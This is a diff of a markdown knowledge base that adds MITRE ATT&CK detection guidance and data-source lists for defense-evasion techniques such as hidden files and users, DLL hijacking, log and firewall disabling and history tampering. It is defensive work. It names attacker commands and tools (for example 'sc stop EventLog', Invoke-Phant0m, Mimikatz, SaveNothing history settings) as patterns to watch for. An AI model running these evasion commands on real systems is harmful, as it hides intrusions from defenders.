@@ -833,6 +1373,19 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Detecting the use of a hidden file system may be exceptionally difficult depending on the implementation. Emphasis may be placed on detecting related aspects of the adversary lifecycle, such as how malware interacts with the hidden file system or how a hidden file system is loaded. Consider looking for anomalous interactions with the Registry or with a particular file on disk. Likewise, if the hidden file system is loaded on boot from reserved disk space, consider shifting focus to detecting [Bootkit](https://attack.mitre.org/techniques/T1542/003) activity.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Modification
+>>-  Firmware: Firmware Modification
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -858,6 +1411,20 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor the file system and shell commands for files being created with a leading "." and the Windows command-line use of attrib.exe to add the hidden attribute.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  File: File Metadata
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -883,6 +1450,26 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for users that may be hidden from the login screen but still present in additional artifacts of usage such as directories and authentication logs. 
+>> 
+>> Monitor processes and command-line events for actions that could be taken to add a new user and subsequently hide it from login screens. Monitor Registry events for modifications to the <code>HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon\SpecialAccounts\UserList</code> key.
+>> 
+>> In macOS, monitor for commands, processes, and file activity in combination with a user that has a userID under 500.(Citation: Cybereason OSX Pirrit) Monitor for modifications to set the <code>Hide500Users</code> key value to <code>TRUE</code> in the <code>/Library/Preferences/com.apple.loginwindow</code> plist file. Monitor the command line for usage of the <code>dscl . create</code> command with the <code>IsHidden</code> attribute set to <code>1</code>.(Citation: Apple Support Hide a User Account) 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Modification
+>>-  Process: Process Creation
+>>-  User Account: User Account Creation
+>>-  User Account: User Account Metadata
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -912,6 +1499,21 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor processes and command-line arguments for actions indicative of hidden windows. In Windows, enable and configure event logging and PowerShell logging to check for the hidden window style. In MacOS, plist files are ASCII text files with a specific format, so they're relatively easy to parse. File monitoring can check for the <code>apple.awt.UIElement</code> or any other suspicious plist tag in plist files and flag them.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Modification
+>>-  Process: Process Creation
+>>-  Script: Script Execution
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -935,6 +1537,18 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -956,6 +1570,25 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Forensic techniques exist to identify information stored in NTFS EA. (Citation: Journey into IR ZeroAccess NTFS EA) Monitor calls to the <code>ZwSetEaFile</code> and <code>ZwQueryEaFile</code> Windows API functions as well as binaries used to interact with EA, (Citation: Oddvar Moe ADS1 Jan 2018) (Citation: Oddvar Moe ADS2 Apr 2018) and consider regularly scanning for the presence of modified information. (Citation: SpectorOps Host-Based Jul 2017)
+>> 
+>> There are many ways to create and interact with ADSs using Windows utilities. Monitor for operations (execution, copies, etc.) with file names that contain colons. This syntax (ex: <code>file.ext:ads[.ext]</code>) is commonly associated with ADSs. (Citation: Microsoft ADS Mar 2014) (Citation: Oddvar Moe ADS1 Jan 2018) (Citation: Oddvar Moe ADS2 Apr 2018) For a more exhaustive list of utilities that can be used to execute and create ADSs, see https://gist.github.com/api0cradle/cdd2d0d0ec9abb686f0e89306e277b8f.
+>> 
+>> The Streams tool of Sysinternals can be used to uncover files with ADSs. The <code>dir /r</code> command can also be used to display ADSs. (Citation: Symantec ADS May 2009) Many PowerShell commands (such as Get-Item, Set-Item, Remove-Item, and Get-ChildItem) can also accept a <code>-stream</code> parameter to interact with ADSs. (Citation: MalwareBytes ADS July 2015) (Citation: Microsoft ADS Mar 2014)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Metadata
+>>-  File: File Modification
+>>-  Process: OS API Execution
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -981,6 +1614,19 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Detection of process argument spoofing may be difficult as adversaries may momentarily modify stored arguments used for malicious execution. These changes may bypass process creation detection and/or later process memory analysis. Consider monitoring for [Process Hollowing](https://attack.mitre.org/techniques/T1055/012), which includes monitoring for process creation (especially those in a suspended state) as well as access and/or modifications of these processes (especially by the parent process) via Windows API calls.(Citation: Nviso Spoof Command Line 2020)(Citation: Mandiant Endpoint Evading 2019)
+>> 
+>> Analyze process behavior to determine if a process is performing actions it usually does not and/or do no align with its logged command-line arguments.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1002,6 +1648,22 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Identify files with the <code>com.apple.ResourceFork</code> extended attribute and large data amounts stored in resource forks. 
+>> 
+>> Monitor command-line activity leveraging the use of resource forks, especially those immediately followed by potentially malicious activity such as creating network connections. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  File: File Metadata
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1025,6 +1687,28 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Consider monitoring for files and processes associated with running a virtual instance, such as binary files associated with common virtualization technologies (ex: VirtualBox, VMware, QEMU, Hyper-V). Consider monitoring the size of virtual machines running on the system. Adversaries may create virtual images which are smaller than those of typical virtual machines.(Citation: Shadowbunny VM Defense Evasion) Network adapter information may also be helpful in detecting the use of virtual instances.
+>> 
+>> Consider monitoring for process command-line arguments that may be atypical for benign use of virtualization software. Usage of virtualization binaries or command-line arguments associated with running a silent installation may be especially suspect (ex. <code>-silent</code>, <code>-ignore-reboot</code>), as well as those associated with running a headless (in the background with no UI) virtual instance (ex. <code>VBoxManage startvm $VM --type headless</code>).(Citation: Shadowbunny VM Defense Evasion) Similarly, monitoring command line arguments which suppress notifications may highlight potentially malicious activity (ex. <code>VBoxManage.exe setextradata global GUI/SuppressMessages "all"</code>).
+>> 
+>> Monitor for commands which enable hypervisors such as Hyper-V.  If virtualization software is installed by the adversary, the Registry may provide detection opportunities. Consider monitoring for [Windows Service](https://attack.mitre.org/techniques/T1543/003), with respect to virtualization software. 
+>> 
+>> Benign usage of virtualization technology is common in enterprise environments, data and events should not be viewed in isolation, but as part of a chain of behavior.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  Image: Image Metadata
+>>-  Process: Process Creation
+>>-  Service: Service Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1048,6 +1732,20 @@ Adversaries may also attempt to hide artifacts associated with malicious behavio
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Detection efforts should be placed finding differences between VBA source code and p-code.(Citation: Walmart Roberts Oct 2018) VBA code can be extracted from p-code before execution with tools such as the pcodedmp disassembler. The oletools toolkit leverages the pcodedmp disassembler to detect VBA stomping by comparing keywords present in the VBA source code and p-code.(Citation: pcodedmp Bontchev)(Citation: oletools toolkit)
+>> 
+>> If the document is opened with a Graphical User Interface (GUI) the malicious p-code is decompiled and may be viewed. However, if the <code>PROJECT</code> stream, which specifies the project properties, is modified in a specific way the decompiled VBA code will not be displayed. For example, adding a module name that is undefined to the <code>PROJECT</code> stream will inhibit attempts of reading the VBA source code through the GUI.(Citation: FireEye VBA stomp Feb 2020)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Metadata
+>>-  Script: Script Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1071,6 +1769,33 @@ There are many ways an adversary may hijack the flow of execution, including by 
 
 </details>
 
+<details><summary>Detection</summary>
+
+Monitor file systems for moving, renaming, replacing, or modifying DLLs. Changes in the set of DLLs that are loaded by a process (compared with past behavior) that do not correlate with known software, patches, etc., are suspicious. Monitor DLLs loaded into a process and detect DLLs that have the same file name but abnormal paths. Modifications to or creation of .manifest and .local redirection files that do not correlate with software updates are suspicious.
+
+Look for changes to binaries and service executables that may normally occur during software updates. If an executable is written, renamed, and/or moved to match an existing service executable, it could be detected and correlated with other suspicious behavior. Hashing of binaries and service executables could be used to detect replacement against historical data.
+
+Monitor for changes to environment variables, as well as the commands to implement these changes.
+
+Monitor processes for unusual activity (e.g., a process that does not use the network begins to do so, abnormal process call trees). Track library metadata, such as a hash, and compare libraries that are loaded at process execution time against previous executions to detect differences that do not correlate with patching or updates.
+
+Service changes are reflected in the Registry. Modification to existing services should not occur frequently. If a service binary path or failure parameters are changed to values that are not typical for that service and does not correlate with software updates, then it may be due to malicious activity. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
+
+Tools such as Sysinternals Autoruns may also be used to detect system changes that could be attempts at persistence, including listing current service information. (Citation: Autoruns for Windows) Suspicious program execution through services may show up as outlier processes that have not been seen before when compared against historical data.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Command: Command Execution
+-  File: File Creation
+-  File: File Modification
+-  Module: Module Load
+-  Process: Process Creation
+-  Service: Service Metadata
+-  Windows Registry: Windows Registry Key Modification
+</details>
+
 <details><summary>SPL</summary>
 
 ```spl
@@ -1090,6 +1815,19 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  Module: Module Load
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1113,6 +1851,20 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> For detecting system and user scope abuse of the COR_PROFILER, monitor the Registry for changes to COR_ENABLE_PROFILING, COR_PROFILER, and COR_PROFILER_PATH that correspond to system and user environment variables that do not correlate to known developer tools. Extra scrutiny should be placed on suspicious modification of these Registry keys by command line tools like wmic.exe, setx.exe, and [Reg](https://attack.mitre.org/software/S0075), monitoring for command-line arguments indicating a change to COR_PROFILER variables may aid in detection. For system, user, and process scope abuse of the COR_PROFILER, monitor for new suspicious unmanaged profiling DLLs loading into .NET processes shortly after the CLR causing abnormal process behavior.(Citation: Red Canary COR_PROFILER May 2020) Consider monitoring for DLL files that are associated with COR_PROFILER environment variables.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Module: Module Load
+>>-  Process: Process Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1159,6 +1911,20 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor file systems for moving, renaming, replacing, or modifying DLLs. Changes in the set of DLLs that are loaded by a process (compared with past behavior) that do not correlate with known software, patches, etc., are suspicious. Monitor DLLs loaded into a process and detect DLLs that have the same file name but abnormal paths. Modifications to or creation of `.manifest` and `.local` redirection files that do not correlate with software updates are suspicious.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Modification
+>>-  Module: Module Load
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1180,6 +1946,21 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor file systems for moving, renaming, replacing, or modifying dylibs. Changes in the set of dylibs that are loaded by a process (compared to past behavior) that do not correlate with known software, patches, etc., are suspicious. Check the system for multiple dylibs with the same name and monitor which versions have historically been loaded into a process. 
+>> 
+>> Run path dependent libraries can include <code>LC_LOAD_DYLIB</code>, <code>LC_LOAD_WEAK_DYLIB</code>, and <code>LC_RPATH</code>. Other special keywords are recognized by the macOS loader are <code>@rpath</code>, <code>@loader_path</code>, and <code>@executable_path</code>.(Citation: Apple Developer Doco Archive Run-Path) These loader instructions can be examined for individual binaries or frameworks using the <code>otool -l</code> command. Objective-See's Dylib Hijacking Scanner can be used to identify applications vulnerable to dylib hijacking.(Citation: Wardle Dylib Hijack Vulnerable Apps)(Citation: Github EmpireProject HijackScanner)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Modification
+>>-  Module: Module Load
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1203,6 +1984,23 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for changes to environment variables and files associated with loading shared libraries such as <code>LD_PRELOAD</code> and <code>DYLD_INSERT_LIBRARIES</code>, as well as the commands to implement these changes.
+>> 
+>> Monitor processes for unusual activity (e.g., a process that does not use the network begins to do so). Track library metadata, such as a hash, and compare libraries that are loaded at process execution time against previous executions to detect differences that do not correlate with patching or updates.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Creation
+>>-  File: File Modification
+>>-  Module: Module Load
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1226,6 +2024,23 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Look for changes to binaries and service executables that may normally occur during software updates. If an executable is written, renamed, and/or moved to match an existing service executable, it could be detected and correlated with other suspicious behavior. Hashing of binaries and service executables could be used to detect replacement against historical data.
+>> 
+>> Look for abnormal process call trees from typical processes and services and for execution of other commands that could relate to Discovery or other adversary techniques.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Modification
+>>-  Module: Module Load
+>>-  Process: Process Creation
+>>-  Service: Service Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1251,6 +2066,19 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Analyze process behavior to determine if a process is performing actions it usually does not, such as opening network connections, reading files, or other suspicious behaviors that could relate to post-compromise behavior.
+>> 
+>> Monitoring Windows API calls indicative of the various types of code injection may generate a significant amount of data and may not be directly useful for defense unless collected under specific circumstances. for known bad sequence of calls, since benign use of API functions may be common and difficult to distinguish from malicious behavior. Windows API calls such as <code>WriteProcessMemory()</code> and <code>NtQueryInformationProcess()</code> with the parameter set to <code>ProcessBasicInformation</code> may be used for this technique.(Citation: Lazarus APT January 2022)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Process: OS API Execution
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1276,6 +2104,21 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor file creation for files named after partial directories and in locations that may be searched for common processes through the environment variable, or otherwise should not be user writable. Monitor the executing process for process executable paths that are named for partial directories. Monitor file creation for programs that are named after Windows system programs or programs commonly executed without a path (such as "findstr," "net," and "python"). If this activity occurs outside of known administration activity, upgrades, installations, or patches, then it may be suspicious.
+>> 
+>> Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  Process: Process Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1301,6 +2144,21 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor file creation for files named after partial directories and in locations that may be searched for common processes through the environment variable, or otherwise should not be user writable. Monitor the executing process for process executable paths that are named for partial directories. Monitor file creation for programs that are named after Windows system programs or programs commonly executed without a path (such as "findstr," "net," and "python"). If this activity occurs outside of known administration activity, upgrades, installations, or patches, then it may be suspicious.
+>> 
+>> Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Modification
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1324,6 +2182,21 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor file creation for files named after partial directories and in locations that may be searched for common processes through the environment variable, or otherwise should not be user writable. Monitor the executing process for process executable paths that are named for partial directories. Monitor file creation for programs that are named after Windows system programs or programs commonly executed without a path (such as "findstr," "net," and "python"). If this activity occurs outside of known administration activity, upgrades, installations, or patches, then it may be suspicious.
+>> 
+>> Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Modification
+>>-  Process: Process Creation
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1345,6 +2218,22 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Look for changes to binaries and service executables that may normally occur during software updates. If an executable is written, renamed, and/or moved to match an existing service executable, it could be detected and correlated with other suspicious behavior. Hashing of binaries and service executables could be used to detect replacement against historical data.
+>> 
+>> Look for abnormal process call trees from typical processes and services and for execution of other commands that could relate to Discovery or other adversary techniques. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- File: File Creation
+>>-  File: File Modification
+>>-  Process: Process Creation
+>>-  Service: Service Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1372,6 +2261,24 @@ There are many ways an adversary may hijack the flow of execution, including by 
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Service changes are reflected in the Registry. Modification to existing services should not occur frequently. If a service binary path or failure parameters are changed to values that are not typical for that service and does not correlate with software updates, then it may be due to malicious activity. Data and events should not be viewed in isolation, but as part of a chain of behavior that could lead to other activities, such as network connections made for Command and Control, learning details about the environment through Discovery, and Lateral Movement.
+>> 
+>> Tools such as Sysinternals Autoruns may also be used to detect system changes that could be attempts at persistence, including listing current service information. (Citation: Autoruns for Windows) Look for changes to services that do not correlate with known software, patch cycles, etc. Suspicious program execution through services may show up as outlier processes that have not been seen before when compared against historical data.
+>> 
+>> Monitor processes and command-line arguments for actions that could be done to modify services. Remote access tools with built-in features may interact directly with the Windows API to perform these functions outside of typical system utilities. Services may also be changed through Windows system management tools such as [Windows Management Instrumentation](https://attack.mitre.org/techniques/T1047) and [PowerShell](https://attack.mitre.org/techniques/T1059/001), so additional logging may need to be configured to gather the appropriate data.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>>-  Service: Service Modification
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1395,6 +2302,37 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 
 
 
+</details>
+
+<details><summary>Detection</summary>
+
+Monitor processes and command-line arguments to see if security tools or logging services are killed or stop running. Monitor Registry edits for modifications to services and startup programs that correspond to security tools.  Lack of log events may be suspicious.
+
+Monitor environment variables and APIs that can be leveraged to disable security measures.
+
+</details>
+
+<details><summary>Data Sources</summary>
+
+- Cloud Service: Cloud Service Disable
+-  Cloud Service: Cloud Service Modification
+-  Command: Command Execution
+-  Driver: Driver Load
+-  File: File Deletion
+-  File: File Modification
+-  Firewall: Firewall Disable
+-  Firewall: Firewall Rule Modification
+-  Process: OS API Execution
+-  Process: Process Creation
+-  Process: Process Metadata
+-  Process: Process Modification
+-  Process: Process Termination
+-  Script: Script Execution
+-  Sensor Health: Host Status
+-  Service: Service Metadata
+-  User Account: User Account Modification
+-  Windows Registry: Windows Registry Key Deletion
+-  Windows Registry: Windows Registry Key Modification
 </details>
 
 <details><summary>SPL</summary>
@@ -1424,6 +2362,27 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor processes and command-line arguments for commands that can be used to disable logging. For example, [Wevtutil](https://attack.mitre.org/software/S0645), `auditpol`, `sc stop EventLog`, and offensive tooling (such as [Mimikatz](https://attack.mitre.org/software/S0002) and `Invoke-Phant0m`) may be used to clear logs.(Citation: def_ev_win_event_logging)(Citation: evt_log_tampering)  
+>> 
+>> In Event Viewer, Event ID 1102 under the “Security” Windows Log and Event ID 104 under the “System” Windows Log both indicate logs have been cleared.(Citation: def_ev_win_event_logging) `Service Control Manager Event ID 7035` in Event Viewer may indicate the termination of the EventLog service.(Citation: evt_log_tampering) Additionally, gaps in the logs, e.g. non-sequential Event Record IDs, may indicate that the logs may have been tampered.
+>> 
+>> Monitor the addition of the MiniNT registry key in `HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Control`, which may disable Event Viewer.(Citation: def_ev_win_event_logging)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Application Log: Application Log Content
+>>-  Command: Command Execution
+>>-  Process: Process Creation
+>>-  Script: Script Execution
+>>-  Sensor Health: Host Status
+>>-  Windows Registry: Windows Registry Key Creation
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1447,6 +2406,18 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor cloud logs for modification or creation of new security groups or firewall rules.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Firewall: Firewall Disable
+>>-  Firewall: Firewall Rule Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1468,6 +2439,19 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor logs for API calls to disable logging. In AWS, monitor for: <code>StopLogging</code> and <code>DeleteTrail</code>.(Citation: Stopping CloudTrail from Sending Events to CloudWatch Logs) In GCP, monitor for: <code>google.logging.v2.ConfigServiceV2.UpdateSink</code>.(Citation: Configuring Data Access audit logs)  In Azure, monitor for <code>az monitor diagnostic-settings delete</code>.(Citation: az monitor diagnostic-settings) Additionally, a sudden loss of a log source may indicate that it has been disabled. 
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Cloud Service: Cloud Service Disable
+>>-  Cloud Service: Cloud Service Modification
+>>-  User Account: User Account Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1491,6 +2475,21 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> None
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  File: File Deletion
+>>-  File: File Modification
+>>-  Process: OS API Execution
+>>-  Process: Process Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1516,6 +2515,20 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor processes and command-line arguments to see if firewalls are disabled or modified. Monitor Registry edits to keys that manage firewalls.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Firewall: Firewall Disable
+>>-  Firewall: Firewall Rule Modification
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1547,6 +2560,26 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor processes and command-line arguments to see if security tools/services are killed or stop running. Monitor Registry edits for modifications to services and startup programs that correspond to security tools. Monitoring for changes to other known features used by deployed security tools may also expose malicious activity.
+>> 
+>> Lack of expected log events may be suspicious.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Driver: Driver Load
+>>-  Process: Process Creation
+>>-  Process: Process Termination
+>>-  Sensor Health: Host Status
+>>-  Service: Service Metadata
+>>-  Windows Registry: Windows Registry Key Deletion
+>>-  Windows Registry: Windows Registry Key Modification
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1570,6 +2603,29 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Monitor for commands or other activity that may be indicative of attempts to abuse older or deprecated technologies (ex: <code>powershell –v 2</code>). Also monitor for other abnormal events, such as execution of and/or processes spawning from a version of a tool that is not expected in the environment.
+>> 
+>> Monitor for Windows event ID (EID) 400, specifically the <code>EngineVersion</code> field which shows the version of PowerShell running and may highlight a malicious downgrade attack.(Citation: inv_ps_attacks)
+>> 
+>> Monitor network data to detect cases where HTTP is used instead of HTTPS.
+>> 
+>> Monitor executed commands and arguments that may maliciously modify components of a victim environment in order to hinder or disable defensive mechanisms. Bitlocker can be disabled by calling DisableKeyProtectors and setting DisableCount to 0.(Citation: welivesecurity)
+>> 
+>> Monitor for newly constructed files that may configure system settings to automatically execute a program during system boot or logon to maintain persistence or gain higher-level privileges on compromised systems. Adversaries can construct new files in the EFI System Partition.(Citation: Microsoft Security)(Citation: welivesecurity)
+>> 
+>> Monitor for changes made to Windows Registry keys and/or values related to services and startup programs that correspond to security tools such as HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender. HVCI (Hypervisor-Protected Code Integrity) can be disabled by modifying the registry key to 0, allowing the system to run custom unsigned kernel code.(Citation: Microsoft Security)(Citation: welivesecurity)
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Process: Process Creation
+>>-  Process: Process Metadata
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1597,6 +2653,20 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Correlating a user session with a distinct lack of new commands in their <code>.bash_history</code> can be a clue to suspicious behavior. Additionally, users checking or changing their <code>HISTCONTROL</code>, <code>HISTFILE</code>, or <code>HISTFILESIZE</code> environment variables may be suspicious.
+>> 
+>> Monitor for modification of PowerShell command history settings through processes being created with <code>-HistorySaveStyle SaveNothing</code> command-line arguments and use of the PowerShell commands <code>Set-PSReadlineOption -HistorySaveStyle SaveNothing</code> and <code>Set-PSReadLineOption -HistorySavePath {File Path}</code>. Further, [Network Device CLI](https://attack.mitre.org/techniques/T1059/008) commands may also be used to clear or disable historical log data with built-in features native to the network device platform.  Monitor such command activity for unexpected or unauthorized use of commands being run by non-standard users from non-standard locations.
+>>
+>></details>
+>>
+>><details><summary>Data Sources</summary>
+>>
+>>- Command: Command Execution
+>>-  Sensor Health: Host Status
+>></details>
+>
 >><details><summary>SPL</summary>
 >>
 >>```spl
@@ -1624,6 +2694,22 @@ Adversaries may also impair routine operations that contribute to defensive hygi
 >>
 >></details>
 >>
+>><details><summary>Detection</summary>
+>>
+>> Detect lack of reported activity from a host sensor. Different methods of blocking may cause different disruptions in reporting. Systems may suddenly stop reporting all data or only certain kinds of data.
+>> 
